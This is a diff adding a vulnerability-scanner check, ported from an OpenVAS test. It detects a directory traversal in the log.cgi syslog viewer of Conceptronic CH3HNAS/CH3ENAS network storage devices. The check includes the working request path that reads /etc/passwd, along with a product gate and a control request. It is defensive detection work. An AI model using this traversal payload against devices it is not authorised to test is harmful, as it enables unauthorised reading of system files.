@@ -1,0 +1,114 @@
+# Conceptronic CH3HNAS / CH3ENAS network storage — directory traversal in /cgi-bin/log.cgi
+#
+# The syslog viewer log.cgi builds the path of the log it displays from the query string, so
+# "syslog&../../etc/passwd" makes the device return a file outside the log directory.
+#
+# Detection (QoD 75):
+#   1. GET /login.htm: 200 and "Conceptronic", "CH3HNAS" or "CH3ENAS" in the body (product gate).
+#   2. GET /cgi-bin/log.cgi?syslog&../../etc/passwd&Conceptronic2009: the reply must contain a
+#      passwd root line ("root:...:0:0").
+#   3. Control: the same request for a random absent file under /etc must not return a passwd line,
+#      so a device that answers every request with the same content is not reported.
+# Only the matching line is recorded, never the file body. Read-only: three GET requests.
+#
+# No CVE is assigned; CVSS is left at the heuristic value of the issue.
+#
+# Ported from OpenVAS/Greenbone NVT 2012/gb_conceptronic_55369.nasl (GPL-2.0-only).
+# Improvement over the NASL: adds the absent-file control and the 200 status check.
+uid: 2210e5db-f972-4629-8d0c-a5c5c9fe36a7
+name: "Conceptronic network storage log.cgi directory traversal"
+description: |
+  The syslog viewer /cgi-bin/log.cgi of Conceptronic CH3HNAS and CH3ENAS network storage devices does
+  not restrict the log file name it receives and follows "../" sequences. The check identifies the device
+  from /login.htm, requests the traversal URL for /etc/passwd and reports the device when the reply
+  contains the root account line. The same request for a random absent file must not return that line,
+  so a device that answers every request alike is not reported. Only the matching line is recorded.
+cves: []
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [conceptronic, nas, path-traversal, file-read]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+# references: none public
+  # OpenVAS/Greenbone NASL 2012/gb_conceptronic_55369.nasl (GPL-2.0-only)
+
+steps:
+  - id: init-gate
+    action: set_var
+    var_name: gate
+    var_value: {status: 0, body: null}
+
+  - id: init-hit
+    action: set_var
+    var_name: hit
+    var_value: {status: 0, body: null}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {status: 0, body: null}
+
+  - id: gen
+    action: script
+    store_as: rnd
+    code: |
+      #{ name: "noctis" + rand_str(10) }
+
+  - id: probe-gate
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "/login.htm"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: gate
+
+  - id: probe-traversal
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "/cgi-bin/log.cgi?syslog&../../etc/passwd&Conceptronic2009"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    condition: 'gate.status == 200 && type_of(gate.body) == "string" && (stridx(gate.body, "Conceptronic") >= 0 || stridx(gate.body, "CH3HNAS") >= 0 || stridx(gate.body, "CH3ENAS") >= 0)'
+    store_as: hit
+
+  - id: control
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "/cgi-bin/log.cgi?syslog&../../etc/{{rnd.name}}&Conceptronic2009"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    condition: 'hit.status == 200'
+    store_as: ctl
+
+  - id: check
+    action: script
+    code: |
+      let b = if type_of(hit.body) == "string" { hit.body } else { "" };
+      let bc = if type_of(ctl.body) == "string" { ctl.body } else { "" };
+      let m = eregmatch("(root:[^:\\n]*:0:0[^\\n]*)", b);
+      let line = if m.len() > 1 { m[1] } else { "" };
+      let ctl_clean = ctl.status > 0 && !ereg("root:[^:\\n]*:0:0", bc);
+      #{ ok: hit.status == 200 && line != "" && ctl_clean, line: line }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "Conceptronic network storage log.cgi directory traversal"
+        description: "A request to /cgi-bin/log.cgi with a ../ sequence returned the first line of /etc/passwd, while the same request for a random absent file did not."
+        remediation: "Install the vendor's firmware update, or restrict access to the device's web interface to trusted hosts."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET /cgi-bin/log.cgi?syslog&../../etc/passwd&Conceptronic2009 returned: {{res.line}}"
